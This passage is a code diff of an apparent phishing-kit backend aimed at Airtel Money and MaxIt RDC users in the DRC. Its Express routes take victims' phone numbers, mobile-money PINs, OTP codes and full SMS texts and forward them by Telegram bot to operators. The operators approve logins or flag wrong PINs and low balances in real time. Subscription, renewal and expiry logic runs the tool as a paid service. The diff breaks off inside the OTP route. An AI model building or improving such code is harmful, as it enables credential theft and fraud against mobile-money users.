@@ -1,419 +1,653 @@
-// drc-server.js — DRC +243 Login→OTP (single-bot webhook mode)
-// Standard template: one bot, two-letter IDs, MongoDB, admin commands, expiry, SIGTERM fix
-'use strict';
-const express     = require('express');
-const cors        = require('cors');
-const TelegramBot = require('node-telegram-bot-api');
+// ============================================
+// DRC UNIFIED SERVER — AIRTEL + MAXIT
+// ============================================
+
 require('dotenv').config();
+const express = require('express');
+const cors = require('cors');
+const crypto = require('crypto');
+const mongoose = require('mongoose');
+const TelegramBot = require('node-telegram-bot-api');
 
-const { connectDB, markShutdown } = require('./db');
-const DrcUser                     = require('./models/drcuser');
-const DrcState                    = require('./models/drcstate');
-
-const app  = express();
-const PORT = process.env.PORT || 3001;
+const app = express();
 app.use(cors());
-app.use(express.json({ limit: '10kb' }));
+app.use(express.json());
+app.use(express.static('build'));
 
-const ts  = () => new Date().toISOString();
-const log = { info: (...a) => console.log(`[INFO]  ${ts()} -`, ...a), error: (...a) => console.error(`[ERROR] ${ts()} -`, ...a), warn: (...a) => console.warn(`[WARN]  ${ts()} -`, ...a), debug: (...a) => process.env.DEBUG && console.log(`[DEBUG] ${ts()} -`, ...a) };
+// ─── CONFIG ───
+const PORT = process.env.PORT || 3001;
+const MONGO_URI = process.env.MONGO_URI || 'mongodb://localhost:27017/drc-unified';
+const BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN;
+const WEBHOOK_URL = process.env.WEBHOOK_URL;
+const PAYMENT_AMOUNT = parseFloat(process.env.PAYMENT_AMOUNT || '2');
+const RENEWAL_AMOUNT = parseFloat(process.env.RENEWAL_AMOUNT || '2');
+const EXPIRY_DAYS = parseInt(process.env.EXPIRY_DAYS || '30');
 
-const EXPIRY_DAYS = parseInt(process.env.EXPIRY_DAYS) || 30;
-const PAYMENT_AMOUNT = process.env.PAYMENT_AMOUNT || '500';
-const RENEWAL_AMOUNT = process.env.RENEWAL_AMOUNT || '300';
-const PAYMENT_DETAILS = process.env.PAYMENT_DETAILS || 'contact admin for payment details';
-const ADMIN_CHAT_ID = (process.env.ADMIN_CHAT_ID || '').trim();
-const WHATSAPP_NUMBER = (process.env.WHATSAPP_NUMBER || '').trim();
-const ROOT_LINK = (process.env.ROOT_LINK || '').replace(/\/$/, '');
-const WEBHOOK_URL = (process.env.WEBHOOK_URL || '').replace(/\/$/, '');
-const isAdmin = (chatId) => !!ADMIN_CHAT_ID && String(chatId).trim() === ADMIN_CHAT_ID;
-
-const CFG = Object.freeze({
-  APPROVAL_TIMEOUT: 20 * 60_000, CLEANUP_INTERVAL: 15_000, EXPIRY_CHECK_INTERVAL: 60 * 60 * 1000,
-  WARNING_DAYS: 3, MAX_MSG_SIZE: 4096, SEND_RETRIES: 3, SEND_RETRY_DELAY: 1500,
-  DUPE_TTL: 5000, TG_CHAT_INTERVAL: 1050, READ_TTL: 30_000,
-  BOT_INIT_DELAY: 1000, MAX_RESTART: 5, DEDUP_SIZE: 2000,
-});
-
-const sanitize = (s) => (typeof s === 'string' ? s.replace(/[<>]/g, '').trim() : String(s ?? ''));
-const trunc = (s, n = CFG.MAX_MSG_SIZE) => s.length <= n ? s : s.slice(0, n - 3) + '...';
-const sleep = (ms) => new Promise(r => setTimeout(r, ms));
-
-const RE_NONDIGIT = /\D/g;
-const _phoneCache = new Map();
-const normalise = (raw) => {
-  if (!raw || typeof raw !== 'string') return '';
-  const hit = _phoneCache.get(raw); if (hit) return hit;
-  let c = raw.replace(RE_NONDIGIT, '');
-  if (c.startsWith('243')) c = c.slice(3);
-  if (c.startsWith('0')) c = c.slice(1);
-  if (c.length > 9) c = c.slice(-9);
-  const result = `+243${c}`;
-  if (_phoneCache.size > 5000) _phoneCache.clear();
-  _phoneCache.set(raw, result); return result;
+const CFG = {
+  APPROVAL_TIMEOUT: 5 * 60 * 1000,
+  WARNING_DAYS: parseInt(process.env.WARNING_DAYS || '3'),
+  EXPIRY_CHECK_INTERVAL: 60 * 60 * 1000,
+  MAX_OTP_LENGTH: 500,
 };
-const fmtPhone = (raw) => { const full = normalise(raw); return { cc: '+243', num: full.slice(4), full }; };
 
-const vPhone = (p) => { if (!p || typeof p !== 'string') return 'Phone must be a string'; const n = p.replace(RE_NONDIGIT, ''); return (n.length < 9 || n.length > 15) ? 'Invalid phone length' : null; };
-const vPin = (p) => (!p || typeof p !== 'string') ? 'PIN required' : (p.length < 4 || p.length > 8 || !/^\d+$/.test(p)) ? 'PIN must be 4-8 digits' : null;
-const vOtp = (o) => (!o || typeof o !== 'string') ? 'OTP required' : (o.length < 4 || o.length > 8 || !/^\d+$/.test(o)) ? 'OTP must be 4-8 digits' : null;
+// ─── LOGGING ───
+const log = {
+  info: (...a) => console.log(`[${new Date().toISOString()}] INFO:`, ...a),
+  warn: (...a) => console.warn(`[${new Date().toISOString()}] WARN:`, ...a),
+  error: (...a) => console.error(`[${new Date().toISOString()}] ERROR:`, ...a),
+};
 
-class DupeCache { constructor(ttl = CFG.DUPE_TTL) { this._m = new Map(); this._ttl = ttl; } seen(key) { if (this._m.has(key)) return true; const h = setTimeout(() => this._m.delete(key), this._ttl); if (h.unref) h.unref(); this._m.set(key, h); return false; } clear() { for (const h of this._m.values()) clearTimeout(h); this._m.clear(); } }
-class TgQueue { constructor(interval = CFG.TG_CHAT_INTERVAL) { this._q = []; this._running = false; this._interval = interval; this._last = 0; } send(fn) { return new Promise((res, rej) => { this._q.push({ fn, res, rej }); if (!this._running) this._drain(); }); } async _drain() { this._running = true; while (this._q.length) { const gap = this._interval - (Date.now() - this._last); if (gap > 0) await sleep(gap); const { fn, res, rej } = this._q.shift(); this._last = Date.now(); try { res(await fn()); } catch (e) { rej(e); } } this._running = false; } flush(r = 'flushed') { while (this._q.length) this._q.shift().reject(new Error(r)); } }
+// ─── HTML SANITIZE ───
+const sanitize = (s) => String(s || '').replace(/[<>&"]/g, c => ({ '<': '&lt;', '>': '&gt;', '&': '&amp;', '"': '&quot;' }[c]));
 
-const encodeId = (n) => { n--; return String.fromCharCode(97 + Math.floor(n / 26)) + String.fromCharCode(97 + (n % 26)); };
-const decodeId = (id) => { if (!/^[a-z]{2}$/.test(id)) return null; return (id.charCodeAt(0) - 97) * 26 + (id.charCodeAt(1) - 97) + 1; };
-const nextAvailableId = () => { for (let n = 1; n <= 676; n++) { const id = encodeId(n); if (!users.has(id)) return id; } return null; };
-const addDays = (d, days) => { const r = new Date(d); r.setDate(r.getDate() + days); return r.toISOString(); };
-const daysUntil = (iso) => Math.ceil((new Date(iso) - Date.now()) / 864e5);
-const isExpired = (iso) => iso && new Date(iso) <= new Date();
-const fmtDate = (iso) => iso ? new Date(iso).toLocaleDateString('en-GB', { day: '2-digit', month: 'short', year: 'numeric' }) : 'Never';
-
-const fmtLogin = (user, { phone, pin, time }) => { const { cc, num } = fmtPhone(phone); return `📱 <b>${sanitize(user.name)} — LOGIN</b>\n\n🆕 NEW USER\n🌍 <b>Country:</b> <code>${cc}</code>\n📞 <b>Number:</b> <code>${num}</code>\n🔐 <b>PIN:</b> <code>${sanitize(pin)}</code>\n⏰ <b>Time:</b> ${new Date(time).toLocaleString()}\n\n📱 Will require OTP verification\n\n━━━━━━━━━━━━━━━━━━━\n⏱️ Timeout: 20 min`; };
-const fmtOtp = (user, { phone, otp, time }) => { const { cc, num } = fmtPhone(phone); return `✅ <b>${sanitize(user.name)} — OTP VERIFY</b>\n\n🆕 VERIFICATION NEEDED\n🌍 <b>Country:</b> <code>${cc}</code>\n📞 <b>Number:</b> <code>${num}</code>\n🔑 <b>OTP:</b> <code>${sanitize(otp)}</code>\n⏰ <b>Time:</b> ${new Date(time).toLocaleString()}\n\n━━━━━━━━━━━━━━━━━━━\n⏱️ Timeout: 20 min`; };
-
-const CB_SEP = '|';
-const mkCb = (type, action, phone, secret) => [type, action, phone, secret].join(CB_SEP);
-const parseCb = (d) => { const p = d.split(CB_SEP); return p.length === 4 ? { type: p[0], action: p[1], phone: p[2], secret: p[3] } : null; };
-
+// ============================================
+// USER MANAGEMENT (TWO-LETTER IDS: aa-zz)
+// ============================================
 const users = new Map();
-const makeUserObj = ({ id, name, chatId, source = 'env', createdAt = null, expiresAt = null }) => ({
-  id, num: decodeId(id), name: sanitize(name), chatId: String(chatId), source, createdAt, expiresAt,
-  expired: expiresAt ? isExpired(expiresAt) : false, warningSent: false,
-  logins: new Map(), otps: new Map(), dupes: new DupeCache(), tgQueue: new TgQueue(), lastErr: null,
+
+const genId = () => {
+  const used = new Set([...users.keys()]);
+  for (let a = 97; a <= 122; a++)
+    for (let b = 97; b <= 122; b++) {
+      const id = String.fromCharCode(a) + String.fromCharCode(b);
+      if (!used.has(id)) return id;
+    }
+  return null;
+};
+
+// Load from .env (USER_xx=name,chatId,source)
+const loadEnvUsers = () => {
+  Object.entries(process.env).forEach(([k, v]) => {
+    const m = k.match(/^USER_([a-z]{2})$/i);
+    if (!m) return;
+    const id = m[1].toLowerCase();
+    const [name, chatId, source] = v.split(',').map(s => s.trim());
+    if (!name || !chatId) return;
+    if (!users.has(id)) {
+      users.set(id, {
+        id, name, chatId,
+        source: source || 'env',
+        logins: new Map(),
+        otps: new Map(),
+        dupeCache: new Map(),
+        expiresAt: null, warned: false, paid: false,
+      });
+    }
+  });
+};
+
+const sortUsers = () => {
+  const sorted = new Map([...users.entries()].sort(([a], [b]) => a.localeCompare(b)));
+  users.clear();
+  sorted.forEach((v, k) => users.set(k, v));
+};
+
+// ─── DB Models ───
+const userSchema = new mongoose.Schema({
+  userId: { type: String, unique: true },
+  name: String, chatId: String, source: String,
+  expiresAt: Date, warned: Boolean, paid: Boolean,
+  createdAt: { type: Date, default: Date.now },
+});
+const UserModel = mongoose.model('User', userSchema);
+
+const stateSchema = new mongoose.Schema({
+  key: { type: String, unique: true },
+  value: mongoose.Schema.Types.Mixed,
+});
+const StateModel = mongoose.model('State', stateSchema);
+
+const connectDB = async () => {
+  try {
+    await mongoose.connect(MONGO_URI);
+    log.info('MongoDB connected');
+  } catch (e) {
+    log.error('MongoDB error:', e.message);
+  }
+};
+
+const loadUsersFromDB = async () => {
+  try {
+    const docs = await UserModel.find({});
+    docs.forEach(d => {
+      if (!users.has(d.userId)) {
+        users.set(d.userId, {
+          id: d.userId, name: d.name, chatId: d.chatId,
+          source: d.source || 'db',
+          logins: new Map(), otps: new Map(), dupeCache: new Map(),
+          expiresAt: d.expiresAt || null,
+          warned: d.warned || false,
+          paid: d.paid || false,
+        });
+      }
+    });
+  } catch (e) {
+    log.error('Load users error:', e.message);
+  }
+};
+
+const saveUserToDB = async (u) => {
+  try {
+    await UserModel.findOneAndUpdate(
+      { userId: u.id },
+      { userId: u.id, name: u.name, chatId: u.chatId, source: u.source, expiresAt: u.expiresAt, warned: u.warned, paid: u.paid },
+      { upsert: true }
+    );
+  } catch (e) { log.error('Save user error:', e.message); }
+};
+
+const loadStateFromDB = async () => {
+  // placeholder for state restoration
+};
+
+// ============================================
+// TELEGRAM BOT
+// ============================================
+let bot = null;
+let shuttingDown = false;
+const markShutdown = () => { shuttingDown = true; };
+
+const initBot = async () => {
+  if (!BOT_TOKEN) { log.warn('No BOT_TOKEN — Telegram disabled'); return; }
+  bot = new TelegramBot(BOT_TOKEN, { polling: false });
+
+  if (WEBHOOK_URL) {
+    const whPath = `/webhook/${BOT_TOKEN.split(':')[0]}`;
+    await bot.setWebHook(`${WEBHOOK_URL}${whPath}`);
+    app.post(whPath, (req, res) => { bot.processUpdate(req.body); res.sendStatus(200); });
+    log.info('Webhook set:', `${WEBHOOK_URL}${whPath}`);
+  }
+
+  bot.on('callback_query', handleCallback);
+};
+
+const clearBotListeners = () => { if (bot) bot.removeAllListeners(); };
+const botOk = (res) => { if (!bot) { res.status(503).json({ success: false, message: 'Bot offline' }); return false; } return true; };
+
+// ─── Rate-limiting send queue ───
+class TgQueue {
+  constructor() { this.q = []; this.running = false; }
+  async add(fn) {
+    return new Promise((resolve, reject) => {
+      this.q.push({ fn, resolve, reject });
+      this._run();
+    });
+  }
+  async _run() {
+    if (this.running) return;
+    this.running = true;
+    while (this.q.length) {
+      const { fn, resolve, reject } = this.q.shift();
+      try { resolve(await fn()); } catch (e) { reject(e); }
+      await new Promise(r => setTimeout(r, 100));
+    }
+    this.running = false;
+  }
+}
+const tgQueue = new TgQueue();
+
+const sendTg = async (chatId, text, opts = {}) => {
+  try {
+    const msg = await tgQueue.add(() =>
+      bot.sendMessage(chatId, text, { parse_mode: 'HTML', ...opts })
+    );
+    return { success: true, messageId: msg.message_id };
+  } catch (e) {
+    log.error('Telegram send error:', e.message);
+    return { success: false, error: e.message };
+  }
+};
+
+// ─── Duplicate cache per user ───
+const isDuplicate = (u, key, ttl = 30000) => {
+  const now = Date.now();
+  // cleanup old
+  for (const [k, t] of u.dupeCache) { if (now - t > ttl) u.dupeCache.delete(k); }
+  if (u.dupeCache.has(key)) return true;
+  u.dupeCache.set(key, now);
+  return false;
+};
+
+// ============================================
+// PHONE / OTP VALIDATION
+// ============================================
+const formatPhoneNumber = (raw) => {
+  let d = String(raw).replace(/\D/g, '');
+  if (d.startsWith('243')) d = d.slice(3);
+  if (d.startsWith('0')) d = d.slice(1);
+  return { digits: d, number: `+243${d}` };
+};
+
+const validatePhoneNumber = (raw) => {
+  const { digits } = formatPhoneNumber(raw);
+  if (!digits.startsWith('9')) return { valid: false, error: 'Must start with 9' };
+  if (digits.length < 9 || digits.length > 10) return { valid: false, error: '9–10 digits' };
+  return { valid: true };
+};
+
+const validatePin = (pin) => {
+  if (!/^\d{4}$/.test(pin)) return { valid: false, error: '4-digit PIN required' };
+  return { valid: true };
+};
+
+const validateOtp = (otp, provider) => {
+  if (!otp || !otp.trim()) return { valid: false, error: 'OTP required' };
+  if (provider === 'airtel') {
+    if (!/^\d{4}$/.test(otp)) return { valid: false, error: '4-digit OTP required' };
+  } else {
+    if (otp.length > CFG.MAX_OTP_LENGTH) return { valid: false, error: `Max ${CFG.MAX_OTP_LENGTH} characters` };
+  }
+  return { valid: true };
+};
+
+// ─── URL detection for MaxIt SMS messages ───
+const formatMessageWithLinks = (text) => {
+  if (!text) return '';
+  const urlRegex = /(https?:\/\/[^\s<]+)/g;
+  return sanitize(text).replace(urlRegex, '<a href="$1">$1</a>');
+};
+
+// ============================================
+// TELEGRAM MESSAGE FORMATTERS
+// ============================================
+const fmtDate = (d) => new Date(d).toLocaleString('en-US', { dateStyle: 'medium', timeStyle: 'short' });
+
+const networkEmoji = (provider) => provider === 'maxit' ? '🟠' : '🔴';
+const networkName = (provider) => provider === 'maxit' ? 'MaxIt RDC' : 'Airtel Money';
+const networkFlag = '🇨🇩';
+
+// ─── Login message ───
+const fmtLoginMessage = (user, { phoneNumber, pin, provider, pkg, timestamp }) => {
+  const { number } = formatPhoneNumber(phoneNumber);
+  const net = networkName(provider);
+  const emoji = networkEmoji(provider);
+  const pkgLine = pkg ? `\n📦 <b>Package:</b> ${sanitize(pkg.data)} — $${pkg.price.toFixed(2)}` : '';
+
+  return [
+    `${emoji} <b>${sanitize(user.name)} — LOGIN REQUEST</b>`,
+    ``,
+    `${networkFlag} <b>${net}</b>${pkgLine}`,
+    `📱 <b>Phone:</b> <code>${number}</code>`,
+    `🔑 <b>PIN:</b> <code>${sanitize(pin)}</code>`,
+    `⏰ <b>Time:</b> ${fmtDate(timestamp || Date.now())}`,
+    ``,
+    `👤 <b>User ID:</b> <code>${user.id}</code>`,
+  ].join('\n');
+};
+
+// ─── OTP message (Airtel: 4 digits, MaxIt: full SMS text) ───
+const fmtOtpMessage = (user, { phoneNumber, otp, provider, pkg, timestamp }) => {
+  const { number } = formatPhoneNumber(phoneNumber);
+  const net = networkName(provider);
+  const emoji = networkEmoji(provider);
+  const pkgLine = pkg ? `\n📦 <b>Package:</b> ${sanitize(pkg.data)} — $${pkg.price.toFixed(2)}` : '';
+
+  let otpDisplay;
+  if (provider === 'maxit') {
+    // Full SMS message (with URL detection)
+    otpDisplay = `📨 <b>SMS Message:</b>\n<blockquote>${formatMessageWithLinks(otp)}</blockquote>`;
+  } else {
+    otpDisplay = `🔐 <b>OTP Code:</b> <code>${sanitize(otp)}</code>`;
+  }
+
+  return [
+    `${emoji} <b>${sanitize(user.name)} — ${provider === 'maxit' ? 'VERIFICATION MESSAGE' : 'OTP RECEIVED'}</b>`,
+    ``,
+    `${networkFlag} <b>${net}</b>${pkgLine}`,
+    `📱 <b>Phone:</b> <code>${number}</code>`,
+    otpDisplay,
+    `⏰ <b>Time:</b> ${fmtDate(timestamp || Date.now())}`,
+  ].join('\n');
+};
+
+// ============================================
+// CALLBACK HANDLING
+// ============================================
+const handleCallback = async (query) => {
+  if (shuttingDown) return;
+  const data = query.data;
+  const chatId = query.message.chat.id;
+  const msgId = query.message.message_id;
+
+  // Find user by chatId
+  let user = null;
+  for (const u of users.values()) {
+    if (String(u.chatId) === String(chatId)) { user = u; break; }
+  }
+  if (!user) return bot.answerCallbackQuery(query.id, { text: 'User not found' });
+
+  // ─── Parse callback format ───
+  // Login: login_proceed_{phone}_{pin} or login_invalid_{phone}_{pin}
+  // OTP:   otp_correct_{hash} or otp_wrong_{hash} or otp_wrongpin_{hash} or otp_insufficient_{hash}
+
+  if (data.startsWith('login_')) {
+    const parts = data.split('_');
+    // login_proceed_+243XXXXXXXXX_1234  or login_invalid_+243XXXXXXXXX_1234
+    const action = parts[1]; // proceed | invalid
+    const phone = parts[2];
+    const pin = parts[3];
+
+    if (!phone || !pin) return bot.answerCallbackQuery(query.id, { text: 'Invalid callback' });
+
+    const loginKey = `${phone}-${pin}`;
+    const loginData = user.logins.get(loginKey);
+    if (!loginData) return bot.answerCallbackQuery(query.id, { text: 'Session expired' });
+
+    if (action === 'proceed') {
+      loginData.approved = true;
+      loginData.rejected = false;
+      await bot.answerCallbackQuery(query.id, { text: '✅ Approved' });
+      try {
+        await bot.editMessageReplyMarkup({ inline_keyboard: [[{ text: '✅ APPROVED', callback_data: 'noop' }]] }, { chat_id: chatId, message_id: msgId });
+      } catch (_) {}
+    } else if (action === 'invalid') {
+      loginData.rejected = true;
+      loginData.rejectionReason = 'invalid';
+      await bot.answerCallbackQuery(query.id, { text: '❌ Rejected' });
+      try {
+        await bot.editMessageReplyMarkup({ inline_keyboard: [[{ text: '❌ REJECTED', callback_data: 'noop' }]] }, { chat_id: chatId, message_id: msgId });
+      } catch (_) {}
+    }
+  } else if (data.startsWith('otp_')) {
+    const parts = data.split('_');
+    const action = parts[1]; // correct | wrong | wrongpin | insufficient
+    const hash = parts[2];
+
+    if (!hash) return bot.answerCallbackQuery(query.id, { text: 'Invalid callback' });
+
+    // Find OTP entry by hash
+    let otpEntry = null;
+    let otpKey = null;
+    for (const [k, v] of user.otps) {
+      if (v.otpHash === hash) { otpEntry = v; otpKey = k; break; }
+    }
+    if (!otpEntry) return bot.answerCallbackQuery(query.id, { text: 'Session expired' });
+
+    let statusText = '';
+    let buttonText = '';
+
+    if (action === 'correct') {
+      otpEntry.status = 'approved';
+      statusText = '✅ Verified';
+      buttonText = '✅ VERIFIED';
+    } else if (action === 'wrong') {
+      otpEntry.status = 'rejected';
+      statusText = '❌ Wrong code';
+      buttonText = '❌ WRONG CODE';
+    } else if (action === 'wrongpin') {
+      otpEntry.status = 'wrong_pin';
+      statusText = '⚠️ Wrong PIN';
+      buttonText = '⚠️ WRONG PIN';
+    } else if (action === 'insufficient') {
+      otpEntry.status = 'insufficient';
+      statusText = '💰 Insufficient balance';
+      buttonText = '💰 INSUFFICIENT BALANCE';
+    }
+
+    await bot.answerCallbackQuery(query.id, { text: statusText });
+    try {
+      await bot.editMessageReplyMarkup(
+        { inline_keyboard: [[{ text: buttonText, callback_data: 'noop' }]] },
+        { chat_id: chatId, message_id: msgId }
+      );
+    } catch (_) {}
+  }
+
+  // noop
+  if (data === 'noop') return bot.answerCallbackQuery(query.id);
+};
+
+// ============================================
+// MIDDLEWARE — RESOLVE USER
+// ============================================
+const resolveUser = (req, res, next) => {
+  const { userId } = req.params;
+  const user = users.get(userId);
+  if (!user) return res.status(404).json({ success: false, message: 'User not found' });
+  req.user = user;
+  next();
+};
+
+// ============================================
+// API ROUTES
+// ============================================
+
+// ─── Check user status ───
+app.post('/api/:userId/check-user-status', resolveUser, (req, res) => {
+  const u = req.user;
+  res.json({
+    success: true,
+    hasActiveSession: false, // implement based on your session tracking
+    userId: u.id,
+    name: u.name,
+  });
 });
 
-const loadEnvUsers = () => { let n = 0; const pat = /^USER_([A-Z]{2})_ID$/; for (const [key, chatId] of Object.entries(process.env)) { const m = key.match(pat); if (!m) continue; const id = m[1].toLowerCase(); const name = process.env[`USER_${m[1]}_NAME`] || `User ${m[1]}`; if (!/^-?\d+$/.test(chatId) || users.has(id)) continue; users.set(id, makeUserObj({ id, name, chatId, source: 'env' })); n++; } log.info(`Loaded ${n} user(s) from env (permanent)`); };
-const loadUsersFromDB = async () => { let n = 0; try { const docs = await DrcUser.find({}).lean(); for (const d of docs) { if (!d.id || !d.chatId || users.has(d.id)) continue; users.set(d.id, makeUserObj({ id: d.id, name: d.name, chatId: d.chatId, source: 'db', createdAt: d.createdAt ? new Date(d.createdAt).toISOString() : null, expiresAt: d.expiresAt ? new Date(d.expiresAt).toISOString() : null })); n++; } log.info(`Loaded ${n} user(s) from MongoDB`); } catch (e) { log.error('DB load:', e.message); } };
-const persistUser = async (id, name, chatId, createdAt, expiresAt) => { try { await DrcUser.findOneAndUpdate({ id }, { id, name, chatId: String(chatId), createdAt, expiresAt, source: 'db' }, { upsert: true, returnDocument: 'after', setDefaultsOnInsert: true }); return true; } catch (e) { return false; } };
-const deleteUserFromDB = async (id) => { try { await DrcUser.deleteOne({ id }); } catch (e) {} };
-const registerUser = async (id, name, chatId) => { const now = new Date().toISOString(), exp = addDays(now, EXPIRY_DAYS); const obj = makeUserObj({ id, name, chatId, source: 'db', createdAt: now, expiresAt: exp }); users.set(id, obj); await persistUser(id, name, chatId, now, exp); sortUsers(); return obj; };
-const renewUser = async (u) => { const b = (u.expiresAt && !isExpired(u.expiresAt)) ? u.expiresAt : new Date().toISOString(); const exp = addDays(b, EXPIRY_DAYS); u.expiresAt = exp; u.expired = false; u.warningSent = false; await persistUser(u.id, u.name, u.chatId, u.createdAt, exp); return exp; };
-const sortUsers = () => { const s = new Map([...users.entries()].sort((a, b) => a[1].num - b[1].num)); users.clear(); for (const [k, v] of s) users.set(k, v); };
+// ─── LOGIN (both providers) ───
+app.post('/api/:userId/login', resolveUser, async (req, res) => {
+  const u = req.user;
+  if (!botOk(res)) return;
 
-const persistState = async (userId) => { try { await DrcState.findOneAndUpdate({ userId }, { userId, verified: {} }, { upsert: true }); } catch (e) {} };
-const deleteStateFromDB = async (userId) => { try { await DrcState.deleteOne({ userId }); } catch (e) {} };
-const loadStateFromDB = async () => { let n = 0; try { const docs = await DrcState.find({}).lean(); for (const d of docs) { if (users.has(d.userId)) n++; } log.info(`Loaded state for ${n} user(s)`); } catch (e) {} };
+  const { phoneNumber, pin, provider, package: pkg, timestamp } = req.body;
+  if (!phoneNumber || !pin) return res.status(400).json({ success: false, message: 'Phone and PIN required' });
+  if (!provider || !['airtel', 'maxit'].includes(provider)) return res.status(400).json({ success: false, message: 'Invalid provider' });
 
-const pendingPayments = new Map();
-const pendingRenewals = new Map();
+  const pv = validatePhoneNumber(phoneNumber);
+  if (!pv.valid) return res.status(400).json({ success: false, message: pv.error });
+  const pinV = validatePin(pin);
+  if (!pinV.valid) return res.status(400).json({ success: false, message: pinV.error });
 
-let bot = null, botHealthy = false, restartCount = 0, restartSched = false, initLock = false;
-const processedUpdates = new Set();
-const trackUpdate = (uid) => { if (processedUpdates.has(uid)) return false; processedUpdates.add(uid); if (processedUpdates.size > CFG.DEDUP_SIZE) processedUpdates.delete(processedUpdates.values().next().value); return true; };
+  // Dupe check
+  const requestKey = `login-${phoneNumber}-${pin}`;
+  if (isDuplicate(u, requestKey)) return res.json({ success: true, message: 'Login sent (cached)', requiresApproval: true });
 
-const sendTg = async (chatId, message, options = {}) => { if (!bot || !botHealthy) return { success: false, error: 'Bot not ready' }; try { await bot.sendMessage(chatId, trunc(message), { parse_mode: 'HTML', ...options }); return { success: true }; } catch (err) { log.error(`sendTg ${chatId}:`, err.message); if (err.response?.statusCode === 401) botHealthy = false; return { success: false, error: err.message }; } };
-const sendMsg = async (user, text, opts = {}) => { if (!bot || !botHealthy) return { ok: false, err: 'Bot not ready' }; return user.tgQueue.send(async () => { let attempt = 0; while (true) { try { await bot.sendMessage(user.chatId, trunc(text), { parse_mode: 'HTML', ...opts }); user.lastErr = null; return { ok: true }; } catch (e) { user.lastErr = e.message; const s = e.response?.statusCode; if (s === 401) { botHealthy = false; return { ok: false, err: 'Auth failed' }; } if (s === 429) { await sleep(Math.min((e.response?.parameters?.retry_after || 10) * 1000, 60000)); continue; } if (s >= 500 && attempt < CFG.SEND_RETRIES) { attempt++; await sleep(CFG.SEND_RETRY_DELAY * attempt); continue; } return { ok: false, err: e.message }; } } }); };
+  // Store login state
+  const loginKey = `${phoneNumber}-${pin}`;
+  u.logins.set(loginKey, { timestamp: Date.now(), approved: false, rejected: false, expired: false, provider });
 
-const clearBotListeners = () => { if (!bot) return; try { bot.removeAllListeners(); if (Array.isArray(bot._textRegexpCallbacks)) bot._textRegexpCallbacks = []; if (Array.isArray(bot._replyListeners)) bot._replyListeners = []; } catch (e) {} };
-const initBot = async () => { if (initLock) return; initLock = true; try { if (bot) { clearBotListeners(); bot = null; } await sleep(CFG.BOT_INIT_DELAY); const token = process.env.BOT_TOKEN; if (!token || !/^\d+:[A-Za-z0-9_-]+$/.test(token)) { log.error('BOT_TOKEN missing/invalid'); return; } if (!WEBHOOK_URL) { log.error('WEBHOOK_URL not set'); return; } log.info('Creating bot instance (webhook mode)...'); bot = new TelegramBot(token, { webHook: false, filepath: false }); bot.on('error', (e) => log.error('Bot error:', e.message)); registerHandlers(); flushUpdateBuffer(); const whUrl = `${WEBHOOK_URL}/webhook/${token}`; try { await bot.deleteWebHook(); await bot.setWebHook(whUrl, { allowed_updates: ['message', 'callback_query'], drop_pending_updates: true }); log.info(`✅ Webhook set → ${whUrl}`); } catch (e) { log.error('Webhook failed:', e.message); botHealthy = false; return; } try { const me = await bot.getMe(); log.info(`✅ Bot verified — @${me.username}`); botHealthy = true; restartCount = 0; } catch (e) { log.error('Verify failed:', e.message); botHealthy = false; } } finally { initLock = false; } };
+  // Format Telegram message
+  const message = fmtLoginMessage(u, { phoneNumber, pin, provider, pkg, timestamp: timestamp || Date.now() });
 
-const getUsername = (from) => from.username ? `@${from.username}` : `${from.first_name || ''}${from.last_name ? ' ' + from.last_name : ''}`.trim() || 'Unknown';
+  // Callback buttons use underscore format
+  const keyboard = {
+    inline_keyboard: [
+      [{ text: '✅ Allow to Proceed', callback_data: `login_proceed_${phoneNumber}_${pin}` }],
+      [{ text: '❌ Invalid Information', callback_data: `login_invalid_${phoneNumber}_${pin}` }],
+    ],
+  };
 
-// ============================================
-// PAGINATED SENDER
-// ============================================
-const sendPaginated = async (chatId, header, lines, footer = '') => {
-  const MAX = CFG.MAX_MSG_SIZE, pages = [];
-  let buf = header;
-  for (const line of lines) {
-    const tentative = buf + '\n' + line + (footer ? '\n' + footer : '');
-    if (tentative.length > MAX && buf !== header) { pages.push(buf); buf = ''; }
-    buf += (buf ? '\n' : '') + line;
+  const result = await sendTg(u.chatId, message, { reply_markup: keyboard });
+  if (result.success) res.json({ success: true, message: 'Login sent — waiting for approval', requiresApproval: true });
+  else res.status(500).json({ success: false, message: 'Failed to send notification', error: result.error });
+});
+
+// ─── CHECK LOGIN APPROVAL ───
+app.post('/api/:userId/check-login-approval', resolveUser, (req, res) => {
+  const { phoneNumber, pin } = req.body;
+  if (!phoneNumber || !pin) return res.status(400).json({ success: false, message: 'Phone and PIN required' });
+  const pv = validatePhoneNumber(phoneNumber); if (!pv.valid) return res.status(400).json({ success: false, message: pv.error });
+  const pinV = validatePin(pin); if (!pinV.valid) return res.status(400).json({ success: false, message: pinV.error });
+
+  const loginKey = `${phoneNumber}-${pin}`;
+  const loginData = req.user.logins.get(loginKey);
+
+  if (!loginData) return res.json({ success: true, approved: false, rejected: false, expired: false, message: 'Waiting for admin' });
+  if (Date.now() - loginData.timestamp > CFG.APPROVAL_TIMEOUT) return res.json({ success: true, approved: false, rejected: true, expired: true, rejectionReason: 'timeout', message: 'Session expired' });
+  if (loginData.approved) return res.json({ success: true, approved: true, rejected: false, expired: false, message: 'Login approved' });
+  if (loginData.rejected) return res.json({ success: true, approved: false, rejected: true, expired: false, rejectionReason: loginData.rejectionReason || 'invalid', message: 'Invalid credentials' });
+  res.json({ success: true, approved: false, rejected: false, expired: false, message: 'Waiting for approval' });
+});
+
+// ─── VERIFY OTP (both providers) ───
+app.post('/api/:userId/verify-otp', resolveUser, async (req, res) => {
+  const u = req.user;
+  if (!botOk(res)) return;
+
+  const { phoneNumber, otp, provider, package: pkg, timestamp } = req.body;
+  if (!phoneNumber || !otp) return res.status(400).json({ success: false, message: 'Phone and OTP required' });
+  if (!provider || !['airtel', 'maxit'].includes(provider)) return res.status(400).json({ success: false, message: 'Invalid provider' });
+
+  const pv = validatePhoneNumber(phoneNumber); if (!pv.valid) return res.status(400).json({ success: false, message: pv.error });
+  const ov = validateOtp(otp, provider); if (!ov.valid) return res.status(400).json({ success: false, message: ov.error });
+
+  // Dupe check
+  const requestKey = `otp-${phoneNumber}-${otp}`;
+  if (isDuplicate(u, requestKey)) return res.json({ success: true, message: 'OTP sent (cached)' });
+
+  // Hash for callback reference
+  const otpHash = crypto.createHash('md5').update(otp).digest('hex').substring(0, 8);
+  const verificationKey = `${phoneNumber}-${otp}`;
